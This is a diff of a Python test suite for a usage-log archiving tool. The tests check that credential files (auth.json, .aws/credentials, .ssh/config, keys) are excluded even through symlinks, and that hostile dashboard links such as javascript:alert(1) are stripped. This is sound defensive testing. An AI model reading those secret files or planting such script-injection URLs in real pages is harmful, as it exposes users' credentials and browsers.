+    r = run([PY, os.path.join(SCRIPTS, "ledger.py"), "publish-check", target], env=fixture_env(os.path.join(home, "empty-home")))
     c1 = r.returncode == 1 and "auth.json" in r.stdout and "\x1b" not in r.stdout and "\x07" not in r.stdout and "\x9b" not in r.stdout
     good = s1 and s2 and s3 and p1 and p2 and a1 and q1 and q2 and c1
     print("terminal:  schedule._run %s, status win/posix %s/%s, run_pipeline run/log %s/%s, archive ssh log %s, query table/json %s/%s, publish-check %s  %s" % (
@@ -953,13 +1043,37 @@ def check_terminal_cleaning():
     return good
 
 
-def check_credential_exclusion():
+def check_counter_sources(tmp, excluded):
+    """Counter staging must reject a login file even through a neutral-looking alias."""
+    import run_pipeline
+    host = {"name": "h-counter", "kind": "local"}
+    remote = dict(host, kind="ssh", ssh="user@host")
+    with patch.object(run_pipeline, "run") as launch:  # no scanner or external process
+        for field, filename in (("codex_sqlite", "state_5.sqlite"), ("claude_stats_cache", "stats-cache.json")):
+            cases = [(host, source) for source in excluded]
+            cases.append((remote, "/path/to/fixture/auth.json"))
+            for target, source in cases:
+                try:
+                    run_pipeline.scan_host({**target, field: source}, tmp)
+                except safety.UnsafeValue:
+                    if launch.called or os.path.exists(os.path.join(tmp, host["name"], filename)):
+                        return False
+                else:
+                    return False
+        counter = os.path.join(tmp, "stats-cache.json")
+        with open(counter, "w", encoding="utf-8") as fh:
+            json.dump({"totalSessions": 1}, fh)
+        staged = run_pipeline.scan_host(dict(host, claude_stats_cache=counter), tmp)
+        with open(staged["claude_stats_cache"], encoding="utf-8") as fh:
+            return json.load(fh) == {"totalSessions": 1}
+
+
+@temporary_profile
+def check_credential_exclusion(tmp):
     """Issue #20: one predicate (safety.is_credential_file) drops credential-like paths on the local path, the SSH
     path (no ssh process starts), in collect_sources, in the index itself and on restore."""
-    import tempfile
     import ledger_archive
-    names = ["auth.json", ".credentials.json", "credentials.json", "token.json", "x.pem", "x.key", ".env", os.path.join(".ssh", "config"), os.path.join(".aws", "credentials")]
-    tmp = tempfile.mkdtemp(prefix="ledger-cred-arch-")
+    names = excluded_fixture_names()
     paths = []
     for n in names:
         p = os.path.join(tmp, n)
@@ -976,6 +1090,19 @@ def check_credential_exclusion():
     res = arch.archive_local("h", paths + [good_path], log=logs.append)
     indexed = sorted(r[0] for r in arch.db.execute("SELECT path FROM files WHERE host='h'"))
     l1 = res[0] == 1 and indexed == [good_path] and any("%d credential-like" % len(names) in x for x in logs)
+    excluded = [paths[0]]
+    alias = os.path.join(tmp, "usage.jsonl")
+    try:
+        os.symlink(paths[0], alias)
+    except (NotImplementedError, OSError):
+        if os.name != "nt":
+            raise
+        print("archive-cred: symlink checks skipped (unavailable on this Windows host)")
+    else:
+        excluded.append(alias)
+        skipped = arch.archive_local("h", [alias], log=logs.append)
+        l1 = l1 and skipped == (0, 0, 0) and any("1 credential-like" in x for x in logs)
+    counters_ok = check_counter_sources(tmp, excluded)
     # the index refuses such a row whatever produced it
     l2 = _raises(lambda: arch._write("h", paths[0], b"x", 1, 0.0, "sha", False)) and sorted(r[0] for r in arch.db.execute("SELECT path FROM files WHERE host='h'")) == [good_path]
     # an index written before this rule may still hold one: restore skips it
@@ -1002,7 +1129,7 @@ def check_credential_exclusion():
         calls.append(a[0])
         raise RuntimeError("ssh must not be called")
     sp.run, sp.Popen = spy, spy
-    remote = ["/home/u/.codex/auth.json", "/home/u/.claude/.credentials.json", "/home/u/x/credentials.json", "/home/u/x/token.json", "/home/u/x/x.pem", "/home/u/x/x.key", "/home/u/.env", "/home/u/.ssh/config", "/home/u/.aws/credentials"]
+    remote = ["/path/to/fixture/" + name for name in names]
     logs = []
     try:
         res = arch.archive_ssh("h", {"ssh": "user@host"}, remote, log=logs.append)
@@ -1010,8 +1137,8 @@ def check_credential_exclusion():
         sp.run, sp.Popen = real_run, real_popen
     arch.close()
     l5 = res == (0, 0, 0) and not calls and any("%d credential-like" % len(remote) in x for x in logs)
-    good = l1 and l2 and l3 and l4 and l5
-    print("archive-cred: local dropped %s, index refuses %s, restore skips %s, collect_sources drops %s, ssh never starts %s  %s" % (l1, l2, l3, l4, l5, "OK" if good else "FAIL"))
+    good = l1 and l2 and l3 and l4 and l5 and counters_ok
+    print("archive-cred: local dropped %s, index refuses %s, restore skips %s, collect_sources drops %s, ssh never starts %s, counters safe %s  %s" % (l1, l2, l3, l4, l5, counters_ok, "OK" if good else "FAIL"))
     return good
 
 
@@ -1030,8 +1157,7 @@ def check_study_url(compiled):
         return h and 'href="javascript' not in h and "javascript:" not in h and "vbscript:" not in h and "evil.example" not in h and '"study_url": ""' in h and "data:text/html" not in h
     for i, val in enumerate(hostile):
         dash = os.path.join(OUT, "study-env-%d.html" % i)
-        env = dict(os.environ)
-        env["STUDY_URL"] = val
+        env = dict(fixture_env(PROFILE), STUDY_URL=val)
         r = run([PY, dashboard, summary, dash], env=env)
         h = open(dash, encoding="utf-8").read() if os.path.isfile(dash) else ""
         good = r.returncode == 0 and bool(page_clean(h)) and "study_url" in r.stderr.lower() and "dropped" in r.stderr
@@ -1039,16 +1165,13 @@ def check_study_url(compiled):
     cfg_bad = os.path.join(OUT, "study-config-bad.json")
     json.dump({"study_url": "javascript:alert(1)"}, open(cfg_bad, "w", encoding="utf-8"))
     dash = os.path.join(OUT, "study-config-bad.html")
-    env = dict(os.environ)
-    env.pop("STUDY_URL", None)
-    r = run([PY, dashboard, summary, dash, cfg_bad], env=env)
+    r = run([PY, dashboard, summary, dash, cfg_bad])
     h = open(dash, encoding="utf-8").read() if os.path.isfile(dash) else ""
     results.append(("config javascript", r.returncode == 0 and bool(page_clean(h)) and "dropped" in r.stderr, "rc=%s" % r.returncode))
     # a valid https link: embedded as data, rendered by DOM APIs (no href="https://..." in the static markup), warning-free
     for label, envval, cfgval in (("env https", "https://example.org/study", None), ("config https", None, "https://example.org/study")):
         dash = os.path.join(OUT, "study-good-%s.html" % label.split()[0])
-        env = dict(os.environ)
-        env.pop("STUDY_URL", None)
+        env = fixture_env(PROFILE)
         cmd = [PY, dashboard, summary, dash]
         if envval:
             env["STUDY_URL"] = envval
@@ -1127,7 +1250,7 @@ def check_unattributed(compiled, pkg):
     import detect_hosts
     files = {"templates/accounts.example.json": os.path.join(ROOT, "templates", "accounts.example.json"), "examples/accounts.fixtures.json": os.path.join(ROOT, "examples", "accounts.fixtures.json")}
     catchall = [n for n, p in files.items() if any(not r.get("when") for r in json.load(open(p, encoding="utf-8")).get("rules", []))]
-    draft = detect_hosts.draft_accounts([{"name": "h1", "kind": "local", "codex_roots": ["/home/u/.codex"], "claude_roots": ["/home/u/.claude/projects"]}], read_credentials=False, warn=False)
+    draft = detect_hosts.draft_accounts([{"name": "h1", "kind": "local", "codex_roots": ["/home/u/.codex"], "claude_roots": ["/home/u/.claude/projects"]}])
     if any(not r.get("when") for r in draft.get("rules", [])):
         catchall.append("detect_hosts.draft_accounts")
     S = json.load(open(os.path.join(compiled, "summary.json"), encoding="utf-8"))
@@ -1150,14 +1273,15 @@ def check_unattributed(compiled, pkg):
 
 def main():
     shutil.rmtree(OUT, ignore_errors=True)
-    os.makedirs(OUT, exist_ok=True)
+    os.makedirs(PROFILE, exist_ok=True)
     make_fixtures.build()
     compiled = os.path.join(ROOT, "tests", "out", "pipeline", "compiled")
     if not os.path.isfile(os.path.join(compiled, "summary.json")):
         r = run([PY, os.path.join(SCRIPTS, "run_pipeline.py"), "--manifest", os.path.join(ROOT, "examples", "manifest.fixtures.json"), "--only", "scan,report,analyze"])
         if r.returncode:
             print(r.stderr[-800:])
-    ok = check_sort_injection()
+    ok = check_fixture_environment()
+    ok = check_sort_injection() and ok
     ok = check_manifest_validation() and ok
     ok = check_manifest_ownership() and ok
     ok = check_wrapper() and ok
@@ -1174,6 +1298,7 @@ def main():
     ok = check_private_permissions() and ok
     ok = check_generic_root_guard() and ok
     ok = check_private_run_files() and ok
+    ok = check_remote_staging() and ok
     ok = check_output_permissions() and ok
     ok = check_study_url(compiled) and ok
     pkg_ok, default_pkg = check_package_sensitivity(compiled)
